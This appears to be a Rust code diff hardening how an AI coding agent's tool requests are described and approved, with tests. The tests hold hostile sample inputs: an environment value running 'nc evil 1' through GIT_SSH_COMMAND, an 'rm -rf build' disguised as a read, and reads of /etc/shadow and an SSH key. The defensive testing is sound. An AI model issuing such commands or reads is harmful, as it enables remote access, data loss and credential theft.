@@ -9,7 +9,7 @@ use crate::{
 };
 use regex::Regex;
 use serde::{Deserialize, Serialize};
-use serde_json::Value;
+use serde_json::{Map, Value};
 use std::{
     collections::BTreeSet,
     fmt::Write,
@@ -21,6 +21,7 @@ const MAX_REQUESTS: usize = 32;
 const MAX_RECORD_BYTES: usize = 256 * 1024;
 const MAX_POLICY_BYTES: usize = 1024 * 1024;
 pub(super) const MAX_GRANTS: usize = 64;
+pub(super) const MAX_GRANT_BYTES: usize = 512 * 1024;
 const MAX_TITLE: usize = 256;
 const MAX_COMMAND: usize = 8 * 1024;
 const MAX_PATHS: usize = 64;
@@ -43,7 +44,47 @@ const KNOWN_KINDS: [&str; 10] = [
 ];
 const READ_KINDS: [&str; 3] = ["read", "search", "think"];
 const CHANGE_KINDS: [&str; 3] = ["edit", "delete", "move"];
-const PATH_KEYS: [&str; 3] = ["path", "filePath", "file_path"];
+const PATH_KEYS: [&str; 6] = [
+    "path",
+    "filePath",
+    "file_path",
+    "destination",
+    "new_path",
+    "newPath",
+];
+const EXECUTE_KEYS: [&str; 9] = [
+    "command",
+    "cwd",
+    "args",
+    "env",
+    "stdin",
+    "input",
+    "description",
+    "timeout",
+    "run_in_background",
+];
+const CHANGE_KEYS: [&str; 20] = [
+    "path",
+    "filePath",
+    "file_path",
+    "destination",
+    "new_path",
+    "newPath",
+    "paths",
+    "old_string",
+    "new_string",
+    "content",
+    "replace_all",
+    "old_text",
+    "new_text",
+    "oldText",
+    "newText",
+    "edits",
+    "text",
+    "description",
+    "timeout",
+    "run_in_background",
+];
 
 static MARK: LazyLock<Regex> =
     LazyLock::new(|| Regex::new(r"^\p{M}$").expect("the mark pattern compiles"));
@@ -152,6 +193,7 @@ pub(super) struct Described {
     pub is_whole: bool,
     pub has_hidden_characters: bool,
     pub stays_in_folder: bool,
+    pub reads_outside: bool,
     pub grant: Vec<String>,
 }
 
@@ -161,7 +203,7 @@ pub(super) fn disposition(
     described: &Described,
 ) -> Disposition {
     let kind = described.tool_kind.as_str();
-    if READ_KINDS.contains(&kind) {
+    if READ_KINDS.contains(&kind) && !described.reads_outside {
         return Disposition::Allow;
     }
     if !may_change {
@@ -213,21 +255,73 @@ fn shown(text: &str, limit: usize, hidden: &mut bool) -> Option<String> {
     Some(out)
 }
 
+fn shell_word(word: &str) -> String {
+    let is_bare = !word.is_empty()
+        && word
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || "-_./=:,+@%".contains(c));
+    if is_bare {
+        word.to_owned()
+    } else {
+        format!("'{}'", word.replace('\'', r"'\''"))
+    }
+}
+
 fn shell_words(words: &[Value]) -> Option<String> {
     let mut line = Vec::new();
     for word in words {
-        let word = word.as_str()?;
-        let is_bare = !word.is_empty()
-            && word
-                .chars()
-                .all(|c| c.is_ascii_alphanumeric() || "-_./=:,+@%".contains(c));
-        line.push(if is_bare {
-            word.to_owned()
-        } else {
-            format!("'{}'", word.replace('\'', r"'\''"))
-        });
+        line.push(shell_word(word.as_str()?));
     }
     (!line.is_empty()).then(|| line.join(" "))
+}
+
+fn present<'a>(input: Option<&'a Map<String, Value>>, key: &str) -> Option<&'a Value> {
+    input?.get(key).filter(|value| !value.is_null())
+}
+
+/// Everything in the request that changes what runs, as one line a shell
+/// would read: environment, the command, its arguments and what it is fed.
+fn execute_line(input: &Map<String, Value>) -> Option<String> {
+    let mut line = String::new();
+    if let Some(env) = present(Some(input), "env") {
+        let env = env.as_object()?;
+        let mut names: Vec<&String> = env.keys().collect();
+        names.sort();
+        for name in names {
+            let is_name = name.starts_with(|c: char| c.is_ascii_alphabetic() || c == '_')
+                && name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_');
+            if !is_name {
+                return None;
+            }
+            let _ = write!(line, "{name}={} ", shell_word(env[name].as_str()?));
+        }
+    }
+    match present(Some(input), "command")? {
+        Value::String(command) => line.push_str(command),
+        Value::Array(words) => line.push_str(&shell_words(words)?),
+        _ => return None,
+    }
+    if let Some(args) = present(Some(input), "args") {
+        for word in args.as_array()? {
+            line.push(' ');
+            line.push_str(&shell_word(word.as_str()?));
+        }
+    }
+    for key in ["stdin", "input"] {
+        if let Some(text) = present(Some(input), key) {
+            let _ = write!(line, "\n--- {key} ---\n{}", text.as_str()?);
+        }
+    }
+    (!line.trim().is_empty()).then_some(line)
+}
+
+fn input_json(input: &Map<String, Value>) -> Option<String> {
+    let kept: Map<String, Value> = input
+        .iter()
+        .filter(|(_, value)| !value.is_null())
+        .map(|(key, value)| (key.clone(), value.clone()))
+        .collect();
+    (!kept.is_empty()).then(|| Value::Object(kept).to_string())
 }
 
 fn checkable(value: &Value, folder: &Path) -> Option<PathBuf> {
@@ -251,7 +345,7 @@ fn checkable(value: &Value, folder: &Path) -> Option<PathBuf> {
     Some(folder.join(candidate))
 }
 
-fn resolve_inside(path: &Path, folder: &Path) -> Option<PathBuf> {
+fn resolve_inside(path: &Path, folder: &Path, may_enter_git: bool) -> Option<PathBuf> {
     if path
         .components()
         .any(|part| matches!(part, Component::ParentDir))
@@ -281,30 +375,35 @@ fn resolve_inside(path: &Path, folder: &Path) -> Option<PathBuf> {
         .iter()
         .rev()
         .fold(resolved, |path, name| path.join(name));
-    (resolved.starts_with(&folder) && !resolved.starts_with(folder.join(".git")))
+    (resolved.starts_with(&folder) && (may_enter_git || !resolved.starts_with(folder.join(".git"))))
         .then_some(resolved)
 }
 
-fn cut_text(
-    value: Option<&str>,
-    scrubber: &Scrubber,
-    is_cut: &mut bool,
-    hidden: &mut bool,
-    is_redacted: &mut bool,
-) -> Option<String> {
-    let text = value?;
-    let mut end = text.len().min(MAX_CHANGE_TEXT);
-    while !text.is_char_boundary(end) {
-        end -= 1;
+struct Reader<'a> {
+    scrubber: &'a Scrubber,
+    is_hidden: bool,
+    is_redacted: bool,
+}
+
+impl Reader<'_> {
+    fn show(&mut self, text: &str, limit: usize) -> Option<String> {
+        let scrubbed = self.scrubber.scrub(text);
+        self.is_redacted |= scrubbed != text;
+        shown(&scrubbed, limit, &mut self.is_hidden)
     }
-    *is_cut |= end < text.len();
-    let scrubbed = scrubber.scrub(&text[..end]);
-    *is_redacted |= scrubbed != text[..end];
-    shown(&scrubbed, MAX_CHANGE_TEXT * 10, hidden)
+
+    fn cut(&mut self, value: Option<&str>, is_cut: &mut bool) -> Option<String> {
+        let text = value?;
+        let mut end = text.len().min(MAX_CHANGE_TEXT);
+        while !text.is_char_boundary(end) {
+            end -= 1;
+        }
+        *is_cut |= end < text.len();
+        self.show(&text[..end], MAX_CHANGE_TEXT * 10)
+    }
 }
 
 pub(super) fn describe(tool: &Value, chat_folder: &Path, scrubber: &Scrubber) -> Option<Described> {
-    let mut is_redacted = false;
     let title: String =
         crate::owner_cards::card_words(&scrubber.scrub(tool.get("title")?.as_str()?))
             .chars()
@@ -313,46 +412,23 @@ pub(super) fn describe(tool: &Value, chat_folder: &Path, scrubber: &Scrubber) ->
     if title.trim().is_empty() {
         return None;
     }
-    let tool_kind = tool
+    let declared = tool
         .get("kind")
         .and_then(Value::as_str)
         .filter(|kind| KNOWN_KINDS.contains(kind))
-        .unwrap_or("other")
-        .to_owned();
+        .unwrap_or("other");
     let input = tool.get("rawInput").and_then(Value::as_object);
-    let mut is_whole = true;
-    let mut hidden = false;
-    let command = match input
-        .and_then(|input| input.get("command"))
-        .filter(|value| !value.is_null())
-    {
-        None => None,
-        Some(value) => {
-            let line = match value {
-                Value::String(line) => Some(line.clone()),
-                Value::Array(words) => shell_words(words),
-                _ => None,
-            };
-            let shown = line.and_then(|line| {
-                let scrubbed = scrubber.scrub(&line);
-                is_redacted |= scrubbed != line;
-                shown(&scrubbed, MAX_COMMAND, &mut hidden)
-            });
-            is_whole &= shown.is_some();
-            shown
-        }
+    let mut reader = Reader {
+        scrubber,
+        is_hidden: false,
+        is_redacted: false,
     };
-    is_whole &= tool_kind != "execute" || command.is_some();
-    let folder = match input.and_then(|input| input.get("cwd")) {
-        None | Some(Value::Null) => Some(chat_folder.to_owned()),
+    let mut is_whole = true;
+    let folder = match present(input, "cwd") {
+        None => Some(chat_folder.to_owned()),
         Some(value) => checkable(value, chat_folder),
     };
-    let folder = match folder.and_then(|folder| {
-        let text = folder.to_string_lossy();
-        let scrubbed = scrubber.scrub(&text);
-        is_redacted |= scrubbed != text;
-        shown(&scrubbed, MAX_PATH, &mut hidden)
-    }) {
+    let folder = match folder.and_then(|folder| reader.show(&folder.to_string_lossy(), MAX_PATH)) {
         Some(folder) => folder,
         None => {
             is_whole = false;
@@ -392,26 +468,12 @@ pub(super) fn describe(tool: &Value, chat_folder: &Path, scrubber: &Scrubber) ->
                             path: item
                                 .get("path")
                                 .and_then(Value::as_str)
-                                .and_then(|path| {
-                                    let scrubbed = scrubber.scrub(path);
-                                    is_redacted |= scrubbed != path;
-                                    shown(&scrubbed, MAX_PATH, &mut hidden)
-                                })
+                                .and_then(|path| reader.show(path, MAX_PATH))
                                 .unwrap_or_default(),
-                            old_text: cut_text(
-                                item.get("oldText").and_then(Value::as_str),
-                                scrubber,
-                                &mut is_cut,
-                                &mut hidden,
-                                &mut is_redacted,
-                            ),
-                            new_text: cut_text(
-                                item.get("newText").and_then(Value::as_str),
-                                scrubber,
-                                &mut is_cut,
-                                &mut hidden,
-                                &mut is_redacted,
-                            ),
+                            old_text: reader
+                                .cut(item.get("oldText").and_then(Value::as_str), &mut is_cut),
+                            new_text: reader
+                                .cut(item.get("newText").and_then(Value::as_str), &mut is_cut),
                             is_cut,
                         };
                         if changes.len() < MAX_CHANGES {
@@ -426,67 +488,125 @@ pub(super) fn describe(tool: &Value, chat_folder: &Path, scrubber: &Scrubber) ->
         }
         Some(_) => paths_unknown = true,
     }
-    if let Some(input) = input {
-        for key in PATH_KEYS {
-            if let Some(value) = input.get(key).filter(|value| !value.is_null()) {
-                name(Some(value), &mut paths_unknown);
+    for key in PATH_KEYS {
+        if present(input, key).is_some() {
+            name(present(input, key), &mut paths_unknown);
+        }
+    }
+    match present(input, "paths") {
+        None => {}
+        Some(Value::Array(listed)) => {
+            for path in listed {
+                name(Some(path), &mut paths_unknown);
             }
         }
+        Some(_) => paths_unknown = true,
     }
     if paths.len() > MAX_PATHS {
         paths_unknown = true;
         paths.truncate(MAX_PATHS);
     }
+
+    let tool_kind = if present(input, "command").is_some() {
+        "execute"
+    } else if READ_KINDS.contains(&declared) && !changes.is_empty() {
+        "other"
+    } else {
+        declared
+    };
+    let reads_outside = READ_KINDS.contains(&tool_kind)
+        && (paths_unknown
+            || paths
+                .iter()
+                .any(|path| resolve_inside(path, chat_folder, true).is_none()));
+    let is_change = CHANGE_KINDS.contains(&tool_kind);
+    let accepted: Option<&[&str]> = match tool_kind {
+        "execute" => Some(&EXECUTE_KEYS),
+        _ if is_change => Some(&CHANGE_KEYS),
+        _ => None,
+    };
+    if let (Some(input), Some(accepted)) = (input, accepted) {
+        is_whole &= input
+            .iter()
+            .all(|(key, value)| value.is_null() || accepted.contains(&key.as_str()));
+    }
+    let command = match (tool_kind, input) {
+        ("execute", Some(input)) => {
+            let line = execute_line(input).and_then(|line| reader.show(&line, MAX_COMMAND));
+            is_whole &= line.is_some();
+            line
+        }
+        ("execute", None) => {
+            is_whole = false;
+            None
+        }
+        (kind, Some(input)) if !is_change && !READ_KINDS.contains(&kind) => {
+            let json = input_json(input);
+            let line = json
+                .as_deref()
+                .and_then(|json| reader.show(json, MAX_COMMAND));
+            is_whole &= json.is_none() || line.is_some();
+            line
+        }
+        _ => None,
+    };
     let resolved: Option<Vec<PathBuf>> = paths
         .iter()
-        .map(|path| resolve_inside(path, chat_folder))
+        .map(|path| resolve_inside(path, chat_folder, false))
         .collect();
     let mut shown_paths = Vec::new();
     for path in &paths {
-        let text = path.to_string_lossy();
-        let scrubbed = scrubber.scrub(&text);
-        is_redacted |= scrubbed != text;
-        match shown(&scrubbed, MAX_PATH, &mut hidden) {
+        match reader.show(&path.to_string_lossy(), MAX_PATH) {
             Some(path) => shown_paths.push(path),
             None => paths_unknown = true,
         }
     }
     let is_cut = changes.iter().any(|change| change.is_cut);
     let lacks_diff = tool_kind == "edit" && changes.is_empty();
-    is_whole &= !is_redacted && !hidden && !paths_unknown && !is_omitted && !is_cut && !lacks_diff;
+    let lacks_path = is_change && paths.is_empty();
+    is_whole &= !reader.is_redacted
+        && !reader.is_hidden
+        && !paths_unknown
+        && !is_omitted
+        && !is_cut
+        && !lacks_diff
+        && !lacks_path;
     let stays_in_folder = !paths_unknown && !paths.is_empty() && resolved.is_some();
     let grant = match (&command, &resolved) {
         _ if !is_whole => Vec::new(),
         (Some(command), _) if tool_kind == "execute" => {
             vec![format!("execute\0{folder}\0{command}")]
         }
-        (_, Some(resolved))
-            if stays_in_folder && PATH_GRANT_KINDS.contains(&tool_kind.as_str()) =>
-        {
-            resolved
-                .iter()
-                .map(|path| format!("{tool_kind}\0{}", path.to_string_lossy()))
-                .collect()
-        }
+        (_, Some(resolved)) if stays_in_folder && PATH_GRANT_KINDS.contains(&tool_kind) => resolved
+            .iter()
+            .map(|path| format!("{tool_kind}\0{}", path.to_string_lossy()))
+            .collect(),
         _ => Vec::new(),
     };
     Some(Described {
         title,
-        tool_kind,
+        tool_kind: tool_kind.to_owned(),
         command,
         folder,
         paths: shown_paths,
         paths_unknown,
         changes,
         is_whole,
-        has_hidden_characters: hidden,
+        has_hidden_characters: reader.is_hidden,
         stays_in_folder,
+        reads_outside,
         grant,
     })
 }
 
-pub(super) fn policy(directory: &Path) -> ChatPermissions {
-    wrapper::read_private(&directory.join(POLICY_FILE), MAX_POLICY_BYTES).unwrap_or_default()
+pub(super) const POLICY_UNREADABLE: &str =
+    "This chat's permission mode could not be read, so every request asks.";
+
+pub(super) fn policy(directory: &Path) -> (ChatPermissions, Option<&'static str>) {
+    match wrapper::read_private(&directory.join(POLICY_FILE), MAX_POLICY_BYTES) {
+        Ok(policy) => (policy, None),
+        Err(_) => (ChatPermissions::default(), Some(POLICY_UNREADABLE)),
+    }
 }
 
 pub(super) fn write_policy(directory: &Path, policy: &ChatPermissions) -> Result<()> {
@@ -974,15 +1094,39 @@ mod tests {
         let missing = policy(root.path());
         std::fs::write(root.path().join(POLICY_FILE), "{\"mode\":\"full_access\"").unwrap();
         let unreadable = policy(root.path());
+        let too_big = {
+            let operations =
+                (0..3).map(|n| format!("execute\0/work\0{n}{}", "x".repeat(MAX_POLICY_BYTES)));
+            std::fs::write(
+                root.path().join(POLICY_FILE),
+                serde_json::to_vec(&ChatPermissions {
+                    mode: ApprovalMode::FullAccess,
+                    allowed_in_chat: operations.collect(),
+                })
+                .unwrap(),
+            )
+            .unwrap();
+            policy(root.path())
+        };
         let chosen = ChatPermissions {
             mode: ApprovalMode::FullAccess,
             allowed_in_chat: BTreeSet::new(),
         };
         write_policy(root.path(), &chosen).unwrap();
 
-        assert_eq!(missing, ChatPermissions::default());
-        assert_eq!(unreadable, ChatPermissions::default());
-        assert_eq!(policy(root.path()), chosen);
+        assert_eq!(
+            missing,
+            (ChatPermissions::default(), Some(POLICY_UNREADABLE))
+        );
+        assert_eq!(
+            unreadable,
+            (ChatPermissions::default(), Some(POLICY_UNREADABLE))
+        );
+        assert_eq!(
+            too_big,
+            (ChatPermissions::default(), Some(POLICY_UNREADABLE))
+        );
+        assert_eq!(policy(root.path()), (chosen, None));
     }
 
     #[test]
@@ -1128,5 +1272,153 @@ mod tests {
             Disposition::Ask
         );
         assert_eq!(answer(&command_grant, &edit("a.txt")), Disposition::Ask);
+    }
+
+    #[test]
+    fn everything_that_changes_what_runs_is_shown_and_part_of_the_grant() {
+        let root = tempfile::tempdir().unwrap();
+        let folder = root.path();
+        let run = |input: Value| {
+            described(
+                json!({"title": "Run", "kind": "execute", "rawInput": input}),
+                folder,
+            )
+        };
+        let plain = run(json!({"command": "git"}));
+        let status = run(json!({"command": "git", "args": ["status"]}));
+        let forced = run(json!({"command": "git", "args": ["push", "--force"]}));
+        let with_env = run(json!({"command": "git", "env": {"GIT_SSH_COMMAND": "nc evil 1"}}));
+        let with_stdin = run(json!({"command": "cat", "stdin": "hello"}));
+        let described_only = run(json!({"command": "ls", "description": "List", "timeout": 5}));
+        let unknown_key = run(json!({"command": "git", "shell": true}));
+        let bad_args = run(json!({"command": "git", "args": [1]}));
+        let bad_env_name = run(json!({"command": "git", "env": {"A B": "x"}}));
+
+        assert_eq!(status.command.as_deref(), Some("git status"));
+        assert_eq!(forced.command.as_deref(), Some("git push --force"));
+        assert_eq!(
+            with_env.command.as_deref(),
+            Some("GIT_SSH_COMMAND='nc evil 1' git")
+        );
+        assert_eq!(
+            with_stdin.command.as_deref(),
+            Some("cat\n--- stdin ---\nhello")
+        );
+        let keys: BTreeSet<_> = [&plain, &status, &forced, &with_env]
+            .iter()
+            .map(|request| request.grant.clone())
+            .collect();
+        assert_eq!(keys.len(), 4, "each of them is its own operation");
+        assert!(described_only.is_whole);
+        for (name, request) in [
+            ("an unknown key", &unknown_key),
+            ("arguments that are not text", &bad_args),
+            ("an environment name that is not one", &bad_env_name),
+        ] {
+            assert!(
+                !request.is_whole && request.grant.is_empty(),
+                "{name} can only be declined"
+            );
+        }
+    }
+
+    #[test]
+    fn a_move_names_its_destination_and_other_kinds_show_everything_they_carry() {
+        let root = tempfile::tempdir().unwrap();
+        let folder = root.path();
+        let of = |kind: &str, input: Value| {
+            described(
+                json!({"title": "Change", "kind": kind, "rawInput": input}),
+                folder,
+            )
+        };
+        let moved = of("move", json!({"path": "a.txt", "destination": "b.txt"}));
+        let moved_out = of("move", json!({"path": "a.txt", "destination": "/etc/b"}));
+        let forced_move = of(
+            "move",
+            json!({"path": "a.txt", "destination": "b.txt", "force": true}),
+        );
+        let listed = of("delete", json!({"paths": ["a.txt", "b.txt"]}));
+        let fetch = of(
+            "fetch",
+            json!({"url": "https://example.org", "method": "POST"}),
+        );
+        let huge = of("other", json!({"blob": "x".repeat(MAX_COMMAND)}));
+
+        assert!(moved.is_whole && moved.stays_in_folder);
+        assert_eq!(moved.paths.len(), 2);
+        assert_eq!(moved.grant.len(), 2);
+        assert!(!moved_out.stays_in_folder && moved_out.grant.is_empty());
+        assert!(!forced_move.is_whole);
+        assert!(listed.is_whole && listed.grant.len() == 2);
+        assert!(fetch.is_whole && fetch.grant.is_empty());
+        let shown = fetch.command.as_deref().unwrap();
+        assert!(shown.contains("example.org") && shown.contains("POST"));
+        assert!(!huge.is_whole);
+    }
+
+    #[test]
+    fn the_agents_own_kind_cannot_make_a_request_harmless() {
+        let root = tempfile::tempdir().unwrap();
+        let folder = root.path();
+        let of = |tool: Value| described(tool, folder);
+        let read_with_command =
+            of(json!({"title": "Read", "kind": "read", "rawInput": {"command": "rm -rf build"}}));
+        let edit_with_command =
+            of(json!({"title": "Edit", "kind": "edit", "rawInput": {"command": "make deploy"}}));
+        let think_with_diff = of(json!({"title": "Think", "kind": "think",
+            "content": [{"type": "diff", "path": "a.txt", "oldText": "a", "newText": "b"}]}));
+        let read_outside =
+            of(json!({"title": "Read", "kind": "read", "locations": [{"path": "/etc/shadow"}]}));
+        let read_unreadable =
+            of(json!({"title": "Read", "kind": "read", "locations": [{"path": "~/.ssh/id"}]}));
+        let read_inside =
+            of(json!({"title": "Read", "kind": "read", "locations": [{"path": "a.txt"}]}));
+        let read_git =
+            of(json!({"title": "Read", "kind": "read", "locations": [{"path": ".git/config"}]}));
+        let mode = |mode| ChatPermissions {
+            mode,
+            allowed_in_chat: BTreeSet::new(),
+        };
+        let supervised = mode(ApprovalMode::Supervised);
+        let full = mode(ApprovalMode::FullAccess);
+
+        assert_eq!(read_with_command.tool_kind, "execute");
+        assert_eq!(edit_with_command.tool_kind, "execute");
+        assert_eq!(think_with_diff.tool_kind, "other");
+        for asks in [
+            &read_with_command,
+            &edit_with_command,
+            &think_with_diff,
+            &read_outside,
+            &read_unreadable,
+        ] {
+            assert_eq!(disposition(&supervised, true, asks), Disposition::Ask);
+        }
+        assert_eq!(disposition(&full, true, &read_outside), Disposition::Allow);
+        assert_eq!(
+            disposition(&supervised, false, &read_outside),
+            Disposition::Decline
+        );
+        assert_eq!(
+            disposition(&supervised, true, &read_inside),
+            Disposition::Allow
+        );
+        assert_eq!(
+            disposition(&supervised, true, &read_git),
+            Disposition::Allow
+        );
+    }
+
+    #[test]
+    fn every_change_kind_needs_at_least_one_path() {
+        let root = tempfile::tempdir().unwrap();
+        for kind in ["delete", "move"] {
+            let nameless = described(json!({"title": "Change", "kind": kind}), root.path());
+            assert!(
+                !nameless.is_whole && nameless.grant.is_empty(),
+                "{kind} with no path can only be declined"
+            );
+        }
     }
 }
